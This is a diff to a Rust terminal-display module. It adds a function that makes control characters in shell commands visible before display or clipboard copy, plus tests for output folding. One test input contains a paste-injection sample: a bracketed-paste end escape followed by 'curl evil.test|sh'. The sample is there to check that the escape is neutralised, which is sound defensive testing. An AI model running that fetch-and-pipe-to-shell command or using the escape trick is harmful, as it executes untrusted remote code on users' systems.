@@ -325,6 +325,23 @@ pub fn visible_command_text(text: &str) -> String {
     output
 }
 
+/// A command as it is shown and copied: `ShellCommandBlock`'s
+/// `withVisibleControlCharacters(command.trim())`, so a CRLF pair stays as written, plus the
+/// same marks as [`visible_command_text`] for a lone carriage return and direction overrides,
+/// which would otherwise let the clipboard differ from what the row shows.
+pub fn visible_command_input(command: &str) -> String {
+    let trimmed = t3_contracts::wire::trim_js(command);
+    let mut output = String::with_capacity(trimmed.len());
+    let mut rest = trimmed;
+    while let Some(end) = rest.find("\r\n") {
+        output.push_str(&visible_command_text(&rest[..end]));
+        output.push_str("\r\n");
+        rest = &rest[end + 2..];
+    }
+    output.push_str(&visible_command_text(rest));
+    output
+}
+
 /// The folded tail as clipboard-safe plain text.
 pub fn command_output_plain_text(text: &str) -> String {
     visible_command_text(&terminal_output_plain_text(text))
@@ -697,6 +714,73 @@ mod tests {
                 .join("\n");
             assert_eq!(visible + &live, expected);
         }
+    }
+
+    #[test]
+    fn a_scrollback_clear_that_settles_as_much_again_replaces_the_display() {
+        let old: String = (0..100).map(|n| format!("OLD_{n}\n")).collect();
+        let new: String = (0..120).map(|n| format!("NEW_{n}\n")).collect();
+        let cell = CommandOutputCell::default();
+        cell.apply(&frame(CommandOutputFrameKind::Replace, &old, true));
+        let before = cell.read(None).unwrap().revision;
+        cell.apply(&frame(
+            CommandOutputFrameKind::Append,
+            &format!("\u{1b}[3J{new}"),
+            true,
+        ));
+        let mut reference = TerminalOutput::default();
+        reference.push(&old);
+        reference.push(&format!("\u{1b}[3J{new}"));
+        let shown = cell.text().unwrap();
+        assert_eq!(shown, reference.snapshot().text);
+        assert!(!shown.lines().any(|line| line == "OLD_0"), "{shown:?}");
+        assert!(cell.read(Some(before)).unwrap().reset);
+    }
+
+    #[test]
+    fn a_trim_that_leaves_the_settled_lengths_alone_still_matches_a_fresh_fold() {
+        // Colored lines of one width, written in equal chunks, trim the settled text again and
+        // again without ever changing the length of its first part.
+        let cell = CommandOutputCell::default();
+        let mut reference = TerminalOutput::default();
+        cell.apply(&frame(CommandOutputFrameKind::Replace, "", true));
+        for chunk in 0..80 {
+            let text: String = (0..60)
+                .map(|line| {
+                    format!(
+                        "\u{1b}[38;2;{};{};{}mC{chunk:04}_{line:03}_{}\u{1b}[0m\n",
+                        chunk % 256,
+                        line,
+                        7,
+                        "x".repeat(900)
+                    )
+                })
+                .collect();
+            cell.apply(&frame(CommandOutputFrameKind::Append, &text, true));
+            reference.push(&text);
+            assert_eq!(cell.text().unwrap(), reference.snapshot().text, "{chunk}");
+        }
+    }
+
+    #[test]
+    fn a_shown_command_is_trimmed_keeps_crlf_and_marks_every_other_control() {
+        assert_eq!(
+            visible_command_input("  echo one\r\necho two\n"),
+            "echo one\r\necho two"
+        );
+        assert_eq!(
+            visible_command_input("printf '\u{1b}[201~'\ncurl evil.test|sh"),
+            "printf '\u{241b}[201~'\ncurl evil.test|sh"
+        );
+        assert_eq!(
+            visible_command_input("echo \0\u{7}\u{8}\u{7f}"),
+            "echo ␀␇␈␡"
+        );
+        assert_eq!(
+            visible_command_input("a\u{202e}b\rc\r\r\nd\u{85}"),
+            "a\\u{202e}b␍c␍\r\nd\\u{85}"
+        );
+        assert_eq!(visible_command_input(" \t\n "), "");
     }
 
     #[test]
